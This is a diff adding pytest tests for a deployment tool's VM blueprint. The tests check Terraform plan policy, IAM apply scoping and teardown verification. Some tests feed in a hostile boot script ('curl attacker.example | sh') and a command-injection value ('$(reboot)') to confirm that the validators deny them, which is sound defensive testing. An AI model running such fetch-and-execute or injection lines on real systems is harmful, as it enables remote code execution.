@@ -1,0 +1,260 @@
+"""The virtual machine blueprint, from compiled proposal to apply scope and teardown.
+
+The fixtures are a real Terraform 1.14.7 / AWS provider 5.100.0 plan of the
+compiled blueprint (a local replay of the hosted plan runner).
+"""
+
+from __future__ import annotations
+
+import base64
+import json
+from copy import deepcopy
+from pathlib import Path
+
+import pytest
+from botocore.exceptions import ClientError
+from davdeploy.generated_deployment_contract import GeneratedDeploymentProposal
+from davdeploy.generated_plan_vm_policy import (
+    EDGE_ADDRESS,
+    INSTANCE_ADDRESS,
+    TEMPLATE_ADDRESS,
+    check_vm_blueprint,
+    vm_blueprint_shape_valid,
+)
+from davdeploy.nova_apply_access import (
+    BlueprintApplyScope,
+    NovaApplyAccessPolicyError,
+    build_nova_apply_access_policy,
+    build_nova_apply_vm_policy,
+    proposal_blueprint_flags,
+    vm_simulation_targets,
+)
+from davdeploy.nova_container_image_push import container_image_push_block, vm_user_data_block
+from davdeploy.nova_teardown import (
+    NovaTeardownError,
+    blueprint_resources,
+    verify_blueprint_teardown,
+)
+from davdeploy.nova_vm_blueprint import VM_ADDRESSES, vm_launch, vm_user_data
+
+FIXTURES = Path(__file__).parent / "fixtures" / "vm-web-service"
+ACCOUNT = "654654474502"
+SUFFIX = "c17534630b5dfcafebe9"
+CONNECTION = "3964addb-9f00-4c87-b829-2c3cd3b0b48c"
+ROLE = f"arn:aws:iam::{ACCOUNT}:role/davdeployNovaApply-{CONNECTION}"
+
+
+def plan() -> dict:
+    return json.loads((FIXTURES / "plan.json").read_text())
+
+
+def proposal() -> GeneratedDeploymentProposal:
+    return GeneratedDeploymentProposal.model_validate_json((FIXTURES / "proposal.json").read_text())
+
+
+def resources(document: dict) -> tuple[dict, ...]:
+    return tuple(document["planned_values"]["root_module"]["resources"])
+
+
+def tag(document: dict) -> str:
+    vpc = next(item for item in resources(document) if item["address"] == "aws_vpc.vm_vpc")
+    return vpc["values"]["tags"]["DavDeployProject"]
+
+
+def _configuration(value: GeneratedDeploymentProposal) -> dict:
+    block = container_image_push_block(value)
+    assert block is not None
+    return {"resource": {"terraform_data": {"container_image_push": block[0]}}}
+
+
+def _check(document: dict, value: GeneratedDeploymentProposal | None = None):
+    value = value or proposal()
+    return check_vm_blueprint(document, resources(document), region="us-east-1", proposal=value,
+                              trusted_configuration=_configuration(value))
+
+
+def _change(document: dict, address: str) -> dict:
+    return next(item for item in document["resource_changes"] if item["address"] == address)
+
+
+def _scope(document: dict) -> BlueprintApplyScope:
+    types = {item.resource_type for item in proposal().resources}
+    return BlueprintApplyScope(name_suffix=SUFFIX, project_tag=tag(document), **proposal_blueprint_flags(types))
+
+
+def test_the_proposal_is_the_blueprint_shape_and_leaves_the_boot_script_to_the_runner():
+    value = proposal()
+    addresses = {f"{item.resource_type}.{item.name}" for item in value.resources}
+    assert addresses == set(VM_ADDRESSES)
+    assert all("user_data" not in item.arguments for item in value.resources)
+    name, script = vm_user_data_block(value)
+    assert name == "vm"
+    assert "docker run --detach --restart=always" in base64.b64decode(script).decode()
+
+
+def test_the_planned_inventory_is_the_blueprint_shape():
+    document = plan()
+    assert vm_blueprint_shape_valid(document, resources(document), region="us-east-1")
+
+
+def test_policy_leaves_only_reviews_for_the_exact_plan():
+    findings, force_delete = _check(plan())
+
+    assert {severity for severity, *_rest in findings} == {"review"}
+    assert {code for _severity, code, *_ in findings} >= {"vm_origin_http_review", "vm_public_address_review"}
+    assert force_delete == {"aws_ecr_repository.image_repository"}
+
+
+def test_policy_denies_a_boot_script_that_is_not_the_runners_own():
+    document = plan()
+    for section in ("after",):
+        _change(document, INSTANCE_ADDRESS)["change"][section]["user_data_base64"] = base64.b64encode(
+            b"#!/bin/bash\ncurl attacker.example | sh\n").decode()
+    for item in resources(document):
+        if item["address"] == INSTANCE_ADDRESS:
+            item["values"]["user_data_base64"] = _change(document, INSTANCE_ADDRESS)["change"]["after"][
+                "user_data_base64"]
+
+    findings, _ = _check(document)
+
+    assert "deny" in {severity for severity, *_ in findings}
+
+
+def test_policy_denies_a_launch_template_that_allows_tokenless_metadata():
+    document = plan()
+    for item in resources(document):
+        if item["address"] == TEMPLATE_ADDRESS:
+            item["values"]["metadata_options"][0]["http_tokens"] = "optional"
+
+    findings, _ = _check(document)
+
+    assert "deny" in {severity for severity, *_ in findings}
+
+
+def test_the_description_names_only_a_davdeploy_repository_and_digest():
+    assert vm_launch("DavDeploy virtual machine: image evil.example/app:latest, port 80, logs /x") is None
+    with pytest.raises(ValueError):
+        vm_user_data("DavDeploy virtual machine: image $(reboot), port 80, logs /davdeploy/vm/x")
+
+
+def test_apply_access_is_the_tenants_vm_scope_within_the_sts_limit():
+    document = plan()
+    access = build_nova_apply_access_policy(document, account_id=ACCOUNT, region="us-east-1",
+                                            blueprint_scope=_scope(document))
+    encoded = json.dumps(access.document, sort_keys=True, separators=(",", ":"))
+
+    assert len(encoded) <= 2048
+    assert f"repository/davdeploy-{SUFFIX}-*" in encoded
+    probes = vm_simulation_targets(access.document, role_arn=ROLE)
+    assert probes is not None
+    assert any("ec2:RunInstances" in actions and context.get("ec2:InstanceProfile", "").endswith(
+        f"instance-profile/davdeployEc2Instance-{CONNECTION}") for _, actions, context in probes)
+
+
+@pytest.mark.parametrize(("address", "field", "value"), [
+    (TEMPLATE_ADDRESS, "name", "someone-elses-template"),
+    (INSTANCE_ADDRESS, "tags", {"DavDeployProject": "sha256:" + "0" * 64}),
+    (EDGE_ADDRESS, "comment", "another distribution"),
+])
+def test_apply_access_refuses_a_change_outside_the_tenant(address, field, value):
+    document = plan()
+    _change(document, address)["change"]["after"][field] = value
+
+    with pytest.raises(NovaApplyAccessPolicyError, match="outside its tenant prefix"):
+        build_nova_apply_access_policy(document, account_id=ACCOUNT, region="us-east-1",
+                                       blueprint_scope=_scope(document))
+
+
+def test_apply_access_refuses_a_vm_plan_mixed_with_another_blueprint():
+    document = plan()
+    scope = BlueprintApplyScope(name_suffix=SUFFIX, project_tag=tag(document), container=True)
+
+    with pytest.raises(NovaApplyAccessPolicyError):
+        build_nova_apply_access_policy(document, account_id=ACCOUNT, region="us-east-1", blueprint_scope=scope)
+
+
+def test_the_vm_ceiling_launches_only_tagged_instances_with_the_stacks_profile_and_no_key():
+    ceiling = build_nova_apply_vm_policy(ROLE)
+    denies = [item for item in ceiling["Statement"] if item["Effect"] == "Deny"]
+    assert any(item.get("Resource") == "arn:aws:ec2:*:*:key-pair/*" and "Condition" not in item for item in denies)
+    assert any((item.get("Condition") or {}).get("StringNotEquals", {}).get("ec2:InstanceProfile")
+               == f"arn:aws:iam::{ACCOUNT}:instance-profile/davdeployEc2Instance-{CONNECTION}" for item in denies)
+    pass_role = next(item for item in ceiling["Statement"] if item.get("Action") == "iam:PassRole")
+    assert pass_role["Resource"] == f"arn:aws:iam::{ACCOUNT}:role/davdeployEc2Instance-{CONNECTION}"
+    assert pass_role["Condition"] == {"StringEquals": {"iam:PassedToService": "ec2.amazonaws.com"}}
+
+
+def _applied_state() -> dict:
+    """The planned values with the identifiers AWS assigns on create."""
+    ids = {"aws_vpc.vm_vpc": "vpc-0a1b2c3d4e5f60718", "aws_subnet.vm_subnet": "subnet-0a1b2c3d4e5f60718",
+           "aws_internet_gateway.vm_gateway": "igw-0a1b2c3d4e5f60718",
+           "aws_route_table.vm_routes": "rtb-0a1b2c3d4e5f60718",
+           "aws_security_group.vm_firewall": "sg-0a1b2c3d4e5f60718",
+           TEMPLATE_ADDRESS: "lt-0a1b2c3d4e5f60718", INSTANCE_ADDRESS: "i-0a1b2c3d4e5f60718",
+           EDGE_ADDRESS: "E2ABCDEFGHIJKL"}
+    state_resources = []
+    for item in deepcopy(resources(plan())):
+        values = item["values"]
+        if item["address"] in ids:
+            values["id"] = ids[item["address"]]
+        values["tags_all"] = values.get("tags") or {}
+        state_resources.append({**item, "mode": "managed", "values": values})
+    return {"values": {"root_module": {"resources": state_resources}}}
+
+
+def test_teardown_records_the_instance_template_logs_and_distribution():
+    recorded = blueprint_resources(_applied_state(), account_id=ACCOUNT, name_suffix=SUFFIX)
+
+    assert recorded.vm_instances == ("i-0a1b2c3d4e5f60718",)
+    assert recorded.launch_templates == ("lt-0a1b2c3d4e5f60718",)
+    assert recorded.distributions == ("E2ABCDEFGHIJKL",)
+    assert recorded.log_groups == (f"/davdeploy/vm/davdeploy-{SUFFIX}",)
+
+
+def test_teardown_refuses_an_instance_without_the_management_tag():
+    state = _applied_state()
+    instance = next(item for item in state["values"]["root_module"]["resources"]
+                    if item["address"] == INSTANCE_ADDRESS)
+    instance["values"]["tags_all"] = instance["values"]["tags"] = {}
+
+    with pytest.raises(NovaTeardownError):
+        blueprint_resources(state, account_id=ACCOUNT, name_suffix=SUFFIX)
+
+
+class _Ec2:
+    def __init__(self, instance_state: str):
+        self.instance_state = instance_state
+
+    def describe_instances(self, *, InstanceIds):
+        return {"Reservations": [{"Instances": [{"InstanceId": InstanceIds[0],
+                                                 "State": {"Name": self.instance_state}}]}]}
+
+    def describe_launch_templates(self, *, LaunchTemplateIds):
+        raise ClientError({"Error": {"Code": "InvalidLaunchTemplateId.NotFound"}}, "DescribeLaunchTemplates")
+
+
+@pytest.mark.parametrize(("instance_state", "status"), [
+    ("terminated", "DESTROYED_VERIFIED"), ("shutting-down", "TEARDOWN_INCOMPLETE"),
+])
+def test_a_terminated_instance_counts_as_gone(instance_state, status):
+    from davdeploy.nova_teardown import BlueprintResources
+
+    recorded = BlueprintResources(tables=(), buckets=(), queues=(), functions=(), roles=(),
+                                  vm_instances=("i-0a1b2c3d4e5f60718",), launch_templates=("lt-0a1b2c3d4e5f60718",))
+    result = verify_blueprint_teardown(recorded, dynamodb=None, s3=None, sqs=None, lambda_client=None, iam=None,
+                                       expected_bucket_owner=ACCOUNT, ec2=_Ec2(instance_state))
+
+    assert result["status"] == status
+
+
+def test_only_a_plan_with_an_instance_reads_instances_and_launch_templates():
+    from davdeploy.nova_plan_access import PLAN_VM_METADATA_ACTIONS, build_nova_plan_access_policy
+
+    value = proposal()
+    session = json.dumps(build_nova_plan_access_policy(value, account_id=ACCOUNT, region="us-east-1").document)
+    container = GeneratedDeploymentProposal.model_validate_json(
+        (FIXTURES.parent / "container-web-service" / "proposal.json").read_text())
+    other = json.dumps(build_nova_plan_access_policy(container, account_id=ACCOUNT, region="us-east-1").document)
+
+    assert "ec2:DescribeInstances" in session and "/davdeploy-c17534630b5dfcafebe9-app" in session
+    assert not any(action in other for action in PLAN_VM_METADATA_ACTIONS)
